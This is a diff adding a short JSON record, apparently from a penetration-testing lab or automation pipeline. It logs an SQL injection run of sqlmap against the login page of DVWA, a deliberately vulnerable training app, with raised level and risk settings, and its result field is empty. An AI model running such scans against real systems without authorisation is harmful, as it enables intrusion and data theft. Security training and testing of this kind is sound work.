@@ -1,0 +1,15 @@
+{
+  "technique": "sqli",
+  "target": "dvwa",
+  "command": [
+    "sqlmap",
+    "-u",
+    "http://dvwa/login.php",
+    "--batch",
+    "--level=3",
+    "--risk=2",
+    "--output-dir=/root/output/sqlmap",
+    "--random-agent"
+  ],
+  "result": ""
+}
